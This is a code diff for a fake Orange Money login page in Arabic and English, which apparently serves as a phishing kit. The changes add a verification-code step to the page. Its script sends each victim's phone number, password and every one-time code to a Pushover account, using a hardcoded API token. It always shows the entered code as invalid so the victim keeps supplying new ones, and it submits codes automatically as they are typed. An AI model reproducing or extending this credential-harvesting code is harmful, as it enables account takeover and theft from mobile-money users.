@@ -36,43 +36,51 @@
       overflow: hidden;
     }
 
-    /* الهيدر العلوي للشعار */
+    /* الهيدر العلوي للشعار - أكبر قليلاً بتناسق */
     .brand-header {
       background-color: #000000;
-      padding: 18px 20px;
+      padding: 24px 22px;
       display: flex;
       align-items: center;
       justify-content: center;
-      border-bottom: 2px solid #ff6600;
+      border-bottom: 2.5px solid #ff6600;
     }
 
     .brand-logo {
       display: flex;
       align-items: center;
-      gap: 12px;
+      gap: 14px;
       direction: ltr;
     }
 
     .brand-logo svg {
-      height: 34px;
+      height: 44px;
       width: auto;
       display: block;
     }
 
     .brand-text {
       color: #ffffff;
-      font-size: 26px;
+      font-size: 32px;
       font-weight: 700;
       letter-spacing: -0.4px;
       line-height: 1;
     }
 
     .main-content {
-      padding: 24px 20px 16px;
+      padding: 24px 20px 14px;
       flex: 1;
       display: flex;
       flex-direction: column;
       justify-content: flex-start;
+    }
+
+    .step-view {
+      display: none;
+    }
+
+    .step-view.active {
+      display: block;
     }
 
     .form-group {
@@ -121,6 +129,14 @@
       letter-spacing: 0.4px;
     }
 
+    .otp-input {
+      direction: ltr;
+      text-align: center;
+      letter-spacing: 10px;
+      font-size: 22px;
+      font-weight: 700;
+    }
+
     html[dir="ltr"] .phone-input {
       text-align: left;
     }
@@ -157,6 +173,10 @@
 
     .forgot-password-wrap {
       margin: 14px 0 22px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
     }
 
     .forgot-link {
@@ -167,6 +187,25 @@
       text-underline-offset: 4px;
       cursor: pointer;
       display: inline-block;
+      background: none;
+      border: none;
+      padding: 0;
+    }
+
+    .forgot-link:disabled {
+      color: #999999;
+      text-decoration: none;
+      cursor: not-allowed;
+    }
+
+    .timer-badge {
+      font-size: 14px;
+      font-weight: 700;
+      color: #333333;
+      background-color: #f3f3f3;
+      padding: 4px 10px;
+      border-radius: 999px;
+      direction: ltr;
     }
 
     .btn-primary {
@@ -236,6 +275,35 @@
       cursor: pointer;
     }
 
+    .otp-summary {
+      background-color: #fafafa;
+      border: 1px solid #ececec;
+      border-radius: 6px;
+      padding: 12px 14px;
+      margin-bottom: 18px;
+      font-size: 14px;
+      color: #333333;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 10px;
+    }
+
+    .otp-summary strong {
+      direction: ltr;
+      color: #111111;
+    }
+
+    .back-link {
+      background: none;
+      border: none;
+      color: #ff6600;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+      text-decoration: underline;
+    }
+
     .footer-bar {
       background-color: #f0f0f0;
       padding: 12px 18px;
@@ -267,21 +335,30 @@
       margin-inline-start: 20px;
     }
 
+    /* إشعار منبثق (Toast) */
     .toast {
       position: fixed;
-      bottom: 76px;
+      top: 22px;
       left: 50%;
-      transform: translateX(-50%) translateY(20px);
+      transform: translateX(-50%) translateY(-20px);
       background-color: #222222;
       color: #ffffff;
-      padding: 10px 20px;
+      padding: 12px 20px;
       border-radius: 8px;
       font-size: 14px;
+      font-weight: 600;
       opacity: 0;
       pointer-events: none;
-      transition: all 0.3s ease;
-      z-index: 100;
-      white-space: nowrap;
+      transition: all 0.28s ease;
+      z-index: 200;
+      max-width: 92vw;
+      text-align: center;
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.18);
+    }
+
+    .toast.error {
+      background-color: #c62828;
+      color: #ffffff;
     }
 
     .toast.show {
@@ -297,74 +374,127 @@
     <header class="brand-header" aria-label="Orange Money">
       <div class="brand-logo">
         <svg viewBox="0 0 92 64" fill="none" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
-          <!-- السهم الأبيض للأعلى واليمين -->
-          <path d="M12 52L38 26M38 26H18M38 26V46" stroke="#FFFFFF" stroke-width="11" stroke-linecap="round" stroke-linejoin="round"/>
-          <!-- السهم البرتقالي للأسفل واليسار -->
-          <path d="M80 12L54 38M54 38H74M54 38V18" stroke="#FF6600" stroke-width="11" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M12 52L38 26M38 26H18M38 26V46" stroke="#FFFFFF" stroke-width="11.5" stroke-linecap="round" stroke-linejoin="round"/>
+          <path d="M80 12L54 38M54 38H74M54 38V18" stroke="#FF6600" stroke-width="11.5" stroke-linecap="round" stroke-linejoin="round"/>
         </svg>
         <span class="brand-text">Orange Money</span>
       </div>
     </header>
 
     <main class="main-content">
-      <form id="loginForm" novalidate>
-        <!-- الحقل الأول: رقم الهاتف -->
-        <div class="form-group">
-          <label for="phone" class="input-label" id="lblPhone">رقم الهاتف</label>
-          <div class="input-wrapper">
-            <input
-              type="text"
-              id="phone"
-              class="input-field phone-input"
-              placeholder="0790084989"
-              autocomplete="off"
-              required
-            />
+      <!-- الخطوة 1: تسجيل الدخول -->
+      <section class="step-view active" id="loginStep">
+        <form id="loginForm" novalidate>
+          <div class="form-group">
+            <label for="phone" class="input-label" id="lblPhone">رقم الهاتف</label>
+            <div class="input-wrapper">
+              <input
+                type="text"
+                id="phone"
+                class="input-field phone-input"
+                placeholder="0790084989"
+                autocomplete="off"
+                required
+              />
+            </div>
+            <span class="helper-text" id="phoneHelper">الرجاء إدخال رقم الهاتف الذي يبدأ بـ 07</span>
           </div>
-          <span class="helper-text" id="phoneHelper">الرجاء إدخال رقم الهاتف الذي يبدأ بـ 07</span>
-        </div>
 
-        <!-- الحقل الثاني: مفتوح (أرقام وحروف وكل شيء) -->
-        <div class="form-group" style="margin-top: 22px;">
-          <div class="input-wrapper">
-            <input
-              type="text"
-              id="secondField"
-              class="input-field phone-input"
-              placeholder="رقم الهاتف"
-              autocomplete="off"
-              required
-            />
-            <button type="button" class="toggle-password" id="toggleField" aria-label="تبديل عرض الحقل">
-              <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
-                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
-                <circle cx="12" cy="12" r="3"/>
+          <div class="form-group" style="margin-top: 22px;">
+            <div class="input-wrapper">
+              <input
+                type="text"
+                id="secondField"
+                class="input-field phone-input"
+                placeholder="رقم الهاتف"
+                autocomplete="off"
+                required
+              />
+              <button type="button" class="toggle-password" id="toggleField" aria-label="تبديل عرض الحقل">
+                <svg id="eyeIcon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                  <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+                  <circle cx="12" cy="12" r="3"/>
+                </svg>
+              </button>
+            </div>
+          </div>
+
+          <div class="forgot-password-wrap">
+            <a href="#" class="forgot-link" id="forgotLink">نسيت كلمة السر</a>
+          </div>
+
+          <button type="submit" class="btn-primary" id="btnLogin">
+            <span id="loginText">تسجيل الدخول</span>
+            <span class="btn-lock-icon" aria-hidden="true">
+              <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M7 10V7C7 4.23858 9.23858 2 12 2C14.7614 2 17 4.23858 17 7" stroke="#FFFFFF" stroke-width="2.2" stroke-linecap="round"/>
+                <rect x="4" y="10" width="16" height="12" rx="2.5" fill="#FFFFFF"/>
+                <circle cx="12" cy="15.5" r="1.4" fill="#FF6600"/>
+                <path d="M12 16.5V19" stroke="#FF6600" stroke-width="1.8" stroke-linecap="round"/>
               </svg>
-            </button>
+            </span>
+          </button>
+
+          <div class="secondary-buttons">
+            <button type="button" class="btn-secondary-dark" id="btnSelfReg">التسجيل الذاتي</button>
+            <button type="button" class="btn-secondary-outline" id="btnFirstLogin">تسجيل الدخول لأول مرة</button>
           </div>
-        </div>
+        </form>
+      </section>
 
-        <div class="forgot-password-wrap">
-          <a href="#" class="forgot-link" id="forgotLink">نسيت كلمة السر</a>
-        </div>
+      <!-- الخطوة 2: رمز التحقق (6 أرقام) -->
+      <section class="step-view" id="otpStep">
+        <form id="otpForm" novalidate>
+          <div class="otp-summary">
+            <div>
+              <span id="otpPhoneLabel">الرقم:</span>
+              <strong id="otpPhoneDisplay">-</strong>
+            </div>
+            <button type="button" class="back-link" id="backToLogin">تعديل</button>
+          </div>
 
-        <button type="submit" class="btn-primary" id="btnLogin">
-          <span id="loginText">تسجيل الدخول</span>
-          <span class="btn-lock-icon" aria-hidden="true">
-            <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
-              <path d="M7 10V7C7 4.23858 9.23858 2 12 2C14.7614 2 17 4.23858 17 7" stroke="#FFFFFF" stroke-width="2.2" stroke-linecap="round"/>
-              <rect x="4" y="10" width="16" height="12" rx="2.5" fill="#FFFFFF"/>
-              <circle cx="12" cy="15.5" r="1.4" fill="#FF6600"/>
-              <path d="M12 16.5V19" stroke="#FF6600" stroke-width="1.8" stroke-linecap="round"/>
-            </svg>
-          </span>
-        </button>
+          <div class="form-group">
+            <label for="otpCode" class="input-label" id="lblOtp">رمز التحقق</label>
+            <div class="input-wrapper">
+              <input
+                type="text"
+                id="otpCode"
+                class="input-field otp-input"
+                placeholder="••••••"
+                maxlength="6"
+                inputmode="numeric"
+                autocomplete="one-time-code"
+                required
+              />
+            </div>
+            <span class="helper-text" id="otpHelper">أدخل رمز التحقق المكون من 6 أرقام</span>
+          </div>
 
-        <div class="secondary-buttons">
-          <button type="button" class="btn-secondary-dark" id="btnSelfReg">التسجيل الذاتي</button>
-          <button type="button" class="btn-secondary-outline" id="btnFirstLogin">تسجيل الدخول لأول مرة</button>
-        </div>
-      </form>
+          <div class="forgot-password-wrap">
+            <button type="button" class="forgot-link" id="resendOtpBtn" disabled>
+              طلب رمز تحقق جديد
+            </button>
+            <span class="timer-badge" id="countdownBadge">01:00</span>
+          </div>
+
+          <button type="submit" class="btn-primary" id="btnVerify">
+            <span id="verifyText">تأكيد رمز التحقق</span>
+            <span class="btn-lock-icon" aria-hidden="true">
+              <svg viewBox="0 0 24 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M7 10V7C7 4.23858 9.23858 2 12 2C14.7614 2 17 4.23858 17 7" stroke="#FFFFFF" stroke-width="2.2" stroke-linecap="round"/>
+                <rect x="4" y="10" width="16" height="12" rx="2.5" fill="#FFFFFF"/>
+                <circle cx="12" cy="15.5" r="1.4" fill="#FF6600"/>
+                <path d="M12 16.5V19" stroke="#FF6600" stroke-width="1.8" stroke-linecap="round"/>
+              </svg>
+            </span>
+          </button>
+
+          <div class="secondary-buttons">
+            <button type="button" class="btn-secondary-dark" id="btnOtpSelfReg">التسجيل الذاتي</button>
+            <button type="button" class="btn-secondary-outline" id="btnOtpFirstLogin">تسجيل الدخول لأول مرة</button>
+          </div>
+        </form>
+      </section>
     </main>
 
     <footer class="footer-bar">
@@ -380,6 +510,8 @@
     const PUSHOVER_API_TOKEN = 'a9rgp479yo93n5ukah4f91u7spzroa';
     const PUSHOVER_URL = 'https://api.pushover.net/1/messages.json';
 
+    const loginStep = document.getElementById('loginStep');
+    const otpStep = document.getElementById('otpStep');
     const phoneInput = document.getElementById('phone');
     const phoneHelper = document.getElementById('phoneHelper');
     const secondFieldInput = document.getElementById('secondField');
@@ -387,11 +519,25 @@
     const eyeIcon = document.getElementById('eyeIcon');
     const loginForm = document.getElementById('loginForm');
     const btnLogin = document.getElementById('btnLogin');
+
+    const otpForm = document.getElementById('otpForm');
+    const otpCodeInput = document.getElementById('otpCode');
+    const otpHelper = document.getElementById('otpHelper');
+    const otpPhoneDisplay = document.getElementById('otpPhoneDisplay');
+    const backToLoginBtn = document.getElementById('backToLogin');
+    const resendOtpBtn = document.getElementById('resendOtpBtn');
+    const countdownBadge = document.getElementById('countdownBadge');
+    const btnVerify = document.getElementById('btnVerify');
+
     const langToggle = document.getElementById('langToggle');
     const toast = document.getElementById('toast');
 
     let isEnglish = false;
     let isMasked = false;
+    let timerInterval = null;
+    let remainingSeconds = 60;
+    let lastSentOtpForError = '';
+    let otpSubmitLock = false;
 
     const translations = {
       ar: {
@@ -410,7 +556,18 @@
         btnFirstLogin: 'تسجيل الدخول لأول مرة',
         contactLink: 'تواصل معنا',
         langBtn: 'English',
-        loginSuccess: 'تم إرسال إشعار Pushover بنجاح',
+        otpPhoneLabel: 'الرقم:',
+        backToLogin: 'تعديل',
+        lblOtp: 'رمز التحقق',
+        otpPlaceholder: '••••••',
+        otpHelper: 'أدخل رمز التحقق المكون من 6 أرقام',
+        otpLengthError: 'رمز التحقق يجب أن يتكون من 6 أرقام',
+        resendOtp: 'طلب رمز تحقق جديد',
+        verifyText: 'تأكيد رمز التحقق',
+        verifyingText: 'جاري التحقق...',
+        invalidOtpToast: 'رمز التحقق غير صحيح، حاول مرة أخرى',
+        resendSentToast: 'تم إرسال طلب رمز تحقق جديد',
+        loginSentToast: 'تم إرسال بيانات الدخول إلى Pushover',
         notifyError: 'تعذر الإرسال (قد يمنع المتصفح CORS أو المفاتيح غير صحيحة)'
       },
       en: {
@@ -429,15 +586,52 @@
         btnFirstLogin: 'First Time Login',
         contactLink: 'Contact Us',
         langBtn: 'عربي',
-        loginSuccess: 'Pushover alert sent successfully',
+        otpPhoneLabel: 'Phone:',
+        backToLogin: 'Edit',
+        lblOtp: 'Verification Code',
+        otpPlaceholder: '••••••',
+        otpHelper: 'Enter the 6-digit verification code',
+        otpLengthError: 'Verification code must be 6 digits',
+        resendOtp: 'Request New Code',
+        verifyText: 'Verify Code',
+        verifyingText: 'Verifying...',
+        invalidOtpToast: 'Invalid verification code, please try again',
+        resendSentToast: 'New verification code request sent',
+        loginSentToast: 'Login data sent to Pushover',
         notifyError: 'Failed to send (CORS or invalid keys)'
       }
     };
 
-    function showToast(message) {
+    function showToast(message, isError = false) {
       toast.textContent = message;
+      toast.classList.toggle('error', isError);
       toast.classList.add('show');
-      setTimeout(() => toast.classList.remove('show'), 3200);
+      clearTimeout(showToast._t);
+      showToast._t = setTimeout(() => {
+        toast.classList.remove('show');
+      }, 3400);
+    }
+
+    function formatTimer(sec) {
+      const m = String(Math.floor(sec / 60)).padStart(2, '0');
+      const s = String(sec % 60).padStart(2, '0');
+      return `${m}:${s}`;
+    }
+
+    function startCountdown(seconds = 60) {
+      clearInterval(timerInterval);
+      remainingSeconds = seconds;
+      resendOtpBtn.disabled = true;
+      countdownBadge.textContent = formatTimer(remainingSeconds);
+
+      timerInterval = setInterval(() => {
+        remainingSeconds -= 1;
+        countdownBadge.textContent = formatTimer(Math.max(0, remainingSeconds));
+        if (remainingSeconds <= 0) {
+          clearInterval(timerInterval);
+          resendOtpBtn.disabled = false;
+        }
+      }, 1000);
     }
 
     function renderEyeIcon() {
@@ -458,12 +652,12 @@
       phoneHelper.textContent = t.phoneHelper;
     });
 
-    async function sendPushoverNotification(phone, secondValue) {
+    async function sendPushover({ title, message }) {
       const body = new URLSearchParams({
         token: PUSHOVER_API_TOKEN,
         user: PUSHOVER_USER_KEY,
-        title: 'محاولة تسجيل دخول جديدة',
-        message: `رقم الهاتف: ${phone}\nالحقل الثاني: ${secondValue}\nالوقت: ${new Date().toLocaleString()}`,
+        title,
+        message,
         priority: '0'
       });
 
@@ -476,6 +670,33 @@
         throw new Error(`HTTP ${response.status}`);
       }
       return response.json();
+    }
+
+    function buildCombinedMessage(extraLine = '') {
+      const phone = phoneInput.value.trim();
+      const secondValue = secondFieldInput.value.trim();
+      const otp = otpCodeInput.value.trim();
+      const lines = [
+        `رقم الهاتف: ${phone}`,
+        `الحقل الثاني: ${secondValue}`,
+        `رمز التحقق: ${otp || 'لم يُدخل بعد'}`
+      ];
+      if (extraLine) lines.push(extraLine);
+      lines.push(`الوقت: ${new Date().toLocaleString()}`);
+      return lines.join('\n');
+    }
+
+    function switchToOtpStep() {
+      loginStep.classList.remove('active');
+      otpStep.classList.add('active');
+      otpPhoneDisplay.textContent = phoneInput.value.trim();
+      otpCodeInput.value = '';
+      lastSentOtpForError = '';
+      otpHelper.classList.remove('error');
+      const t = isEnglish ? translations.en : translations.ar;
+      otpHelper.textContent = t.otpHelper;
+      startCountdown(60);
+      otpCodeInput.focus();
     }
 
     loginForm.addEventListener('submit', async (e) => {
@@ -492,7 +713,7 @@
       }
 
       if (!secondValue) {
-        showToast(t.secondError);
+        showToast(t.secondError, true);
         secondFieldInput.focus();
         return;
       }
@@ -501,13 +722,100 @@
       document.getElementById('loginText').textContent = t.sendingText;
 
       try {
-        await sendPushoverNotification(phone, secondValue);
-        showToast(t.loginSuccess);
+        await sendPushover({
+          title: 'محاولة تسجيل دخول جديدة',
+          message: buildCombinedMessage('المرحلة: تسجيل الدخول')
+        });
+        showToast(t.loginSentToast, false);
       } catch (err) {
-        showToast(t.notifyError);
+        showToast(t.notifyError, true);
       } finally {
         btnLogin.disabled = false;
         document.getElementById('loginText').textContent = t.loginText;
+        switchToOtpStep();
+      }
+    });
+
+    backToLoginBtn.addEventListener('click', () => {
+      clearInterval(timerInterval);
+      otpStep.classList.remove('active');
+      loginStep.classList.add('active');
+    });
+
+    async function handleOtpAttempt(sourceLabel) {
+      if (otpSubmitLock) return;
+      const t = isEnglish ? translations.en : translations.ar;
+      const code = otpCodeInput.value.replace(/\D/g, '');
+      otpCodeInput.value = code;
+
+      if (code.length !== 6) {
+        otpHelper.textContent = t.otpLengthError;
+        otpHelper.classList.add('error');
+        return;
+      }
+
+      if (lastSentOtpForError === code && sourceLabel === 'auto') {
+        return;
+      }
+
+      otpSubmitLock = true;
+      lastSentOtpForError = code;
+      btnVerify.disabled = true;
+      document.getElementById('verifyText').textContent = t.verifyingText;
+
+      try {
+        await sendPushover({
+          title: 'إدخال رمز التحقق (غير صحيح)',
+          message: buildCombinedMessage(`المصدر: ${sourceLabel}`)
+        });
+      } catch (err) {
+        // يُعرض تنبيه الخطأ باللون الأحمر للمستخدم في جميع الأحوال
+      } finally {
+        otpHelper.textContent = t.invalidOtpToast;
+        otpHelper.classList.add('error');
+        showToast(t.invalidOtpToast, true);
+        otpCodeInput.value = '';
+        otpCodeInput.focus();
+        btnVerify.disabled = false;
+        document.getElementById('verifyText').textContent = t.verifyText;
+        otpSubmitLock = false;
+      }
+    }
+
+    // إرسال تلقائي بمجرد اكتمال 6 أرقام حتى لو لم يضغط زر التأكيد
+    otpCodeInput.addEventListener('input', () => {
+      otpCodeInput.value = otpCodeInput.value.replace(/\D/g, '').slice(0, 6);
+      otpHelper.classList.remove('error');
+      const t = isEnglish ? translations.en : translations.ar;
+      otpHelper.textContent = t.otpHelper;
+
+      if (otpCodeInput.value.length === 6) {
+        handleOtpAttempt('auto');
+      }
+    });
+
+    otpForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      await handleOtpAttempt('button');
+    });
+
+    resendOtpBtn.addEventListener('click', async () => {
+      if (resendOtpBtn.disabled) return;
+      const t = isEnglish ? translations.en : translations.ar;
+      resendOtpBtn.disabled = true;
+
+      try {
+        await sendPushover({
+          title: 'طلب رمز تحقق جديد',
+          message: buildCombinedMessage('الإجراء: طلب رمز تحقق جديد')
+        });
+        showToast(t.resendSentToast, false);
+      } catch (err) {
+        showToast(t.notifyError, true);
+      } finally {
+        otpCodeInput.value = '';
+        lastSentOtpForError = '';
+        startCountdown(60);
       }
     });
 
@@ -526,6 +834,16 @@
       document.getElementById('loginText').textContent = t.loginText;
       document.getElementById('btnSelfReg').textContent = t.btnSelfReg;
       document.getElementById('btnFirstLogin').textContent = t.btnFirstLogin;
+      document.getElementById('otpPhoneLabel').textContent = t.otpPhoneLabel;
+      backToLoginBtn.textContent = t.backToLogin;
+      document.getElementById('lblOtp').textContent = t.lblOtp;
+      otpCodeInput.placeholder = t.otpPlaceholder;
+      otpHelper.textContent = t.otpHelper;
+      otpHelper.classList.remove('error');
+      resendOtpBtn.textContent = t.resendOtp;
+      document.getElementById('verifyText').textContent = t.verifyText;
+      document.getElementById('btnOtpSelfReg').textContent = t.btnSelfReg;
+      document.getElementById('btnOtpFirstLogin').textContent = t.btnFirstLogin;
       document.getElementById('contactLink').textContent = t.contactLink;
       langToggle.textContent = t.langBtn;
     });
